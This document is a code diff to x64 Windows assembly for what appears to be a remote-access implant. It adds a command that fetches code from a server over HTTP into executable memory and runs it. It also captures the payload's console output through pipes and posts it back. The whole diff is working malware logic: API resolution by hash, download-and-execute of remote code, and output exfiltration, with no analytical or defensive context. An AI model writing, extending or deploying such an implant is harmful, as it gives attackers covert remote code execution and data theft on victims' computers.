@@ -69,6 +69,16 @@ search_kernel32:
     call lookup_api
     mov [rbp - 192], rax
 
+    mov rcx, r12
+    mov r8d, 0x7487d823
+    call lookup_api
+    mov [rbp - 200], rax
+
+    mov rcx, r12
+    mov r8d, 0x749fd823
+    call lookup_api
+    mov [rbp - 208], rax
+
 load_wininet:
     mov rax, 0x2e74656e696e6977
     mov [rbp - 320], rax
@@ -186,9 +196,10 @@ open_get_request:
     mov [rbp - 352], rax
     mov rax, 0x6e65746e6f632d70
     mov [rbp - 344], rax
-    mov rax, 0x2f73656c69662f74
-    mov [rbp - 336], rax
-    mov byte ptr [rbp - 328], 0
+    mov eax, 0x61642f74
+    mov [rbp - 336], eax
+    mov word ptr [rbp - 332], 0x6174
+    mov byte ptr [rbp - 330], 0
     lea r8, [rbp - 352]
 
     mov rcx, r15
@@ -253,6 +264,9 @@ read_command:
 
     cmp byte ptr [rbp - 2048], 0xFC
     je execute_shellcode
+
+    cmp byte ptr [rbp - 2048], 0xFD
+    je execute_assembly
 
 execute_with_pipes:
     lea rdi, [rbp - 400]
@@ -485,6 +499,147 @@ execute_shellcode:
     call [rbp - 192]
     add rsp, 32
 
+    jmp close_get_request
+
+execute_assembly:
+    xor rcx, rcx
+    mov rdx, 0x100000
+    mov r8, 0x3000
+    mov r9, 0x40
+    sub rsp, 32
+    call [rbp - 64]
+    add rsp, 32
+    test rax, rax
+    jz close_get_request
+
+    mov [rbp - 176], rax
+
+    mov rdi, [rbp - 176]
+    lea rsi, [rbp - 2047]
+    mov rcx, r12
+    dec rcx
+    rep movsb
+
+    mov rax, r12
+    dec rax
+    mov [rbp - 152], rax
+
+read_shellcode_chunks:
+    mov rax, [rbp - 176]
+    add rax, [rbp - 152]
+    mov rdx, rax
+    mov rcx, [rbp - 120]
+    mov r8, 0x8000
+    lea r9, [rbp - 160]
+    sub rsp, 32
+    call [rbp - 104]
+    add rsp, 32
+    test eax, eax
+    jz shellcode_recv_done
+    mov eax, [rbp - 160]
+    test eax, eax
+    jz shellcode_recv_done
+    add [rbp - 152], rax
+    jmp read_shellcode_chunks
+
+shellcode_recv_done:
+    mov rcx, -11
+    sub rsp, 32
+    call [rbp - 200]
+    add rsp, 32
+    mov [rbp - 184], rax
+
+    mov rcx, -12
+    sub rsp, 32
+    call [rbp - 200]
+    add rsp, 32
+    mov [rbp - 216], rax
+
+    lea rcx, [rbp - 136]
+    lea rdx, [rbp - 144]
+    xor r8, r8
+    xor r9, r9
+    sub rsp, 32
+    call [rbp - 32]
+    add rsp, 32
+    test eax, eax
+    jz assembly_free_bail
+
+    mov rcx, -11
+    mov rdx, [rbp - 144]
+    sub rsp, 32
+    call [rbp - 208]
+    add rsp, 32
+
+    mov rcx, -12
+    mov rdx, [rbp - 144]
+    sub rsp, 32
+    call [rbp - 208]
+    add rsp, 32
+
+    mov rdi, [rbp - 176]
+    call rdi
+
+    mov rcx, [rbp - 144]
+    sub rsp, 32
+    call [rbp - 24]
+    add rsp, 32
+
+    mov rcx, -11
+    mov rdx, [rbp - 184]
+    sub rsp, 32
+    call [rbp - 208]
+    add rsp, 32
+
+    mov rcx, -12
+    mov rdx, [rbp - 216]
+    sub rsp, 32
+    call [rbp - 208]
+    add rsp, 32
+
+    mov qword ptr [rbp - 152], 0
+
+read_assembly_output:
+    lea rdx, [rbp - 6144]
+    add rdx, [rbp - 152]
+    mov rcx, [rbp - 136]
+    mov r8, 2000
+    lea r9, [rbp - 160]
+    sub rsp, 48
+    mov qword ptr [rsp + 32], 0
+    call [rbp - 48]
+    add rsp, 48
+    test eax, eax
+    jz assembly_read_done
+    mov eax, [rbp - 160]
+    test eax, eax
+    jz assembly_read_done
+    add [rbp - 152], rax
+    cmp qword ptr [rbp - 152], 4000
+    jb read_assembly_output
+
+assembly_read_done:
+    mov rcx, [rbp - 136]
+    sub rsp, 32
+    call [rbp - 24]
+    add rsp, 32
+
+    mov rcx, [rbp - 176]
+    xor rdx, rdx
+    mov r8, 0x8000
+    sub rsp, 32
+    call [rbp - 192]
+    add rsp, 32
+
+    jmp open_post_request
+
+assembly_free_bail:
+    mov rcx, [rbp - 176]
+    xor rdx, rdx
+    mov r8, 0x8000
+    sub rsp, 32
+    call [rbp - 192]
+    add rsp, 32
     jmp close_get_request
 
 close_get_request:
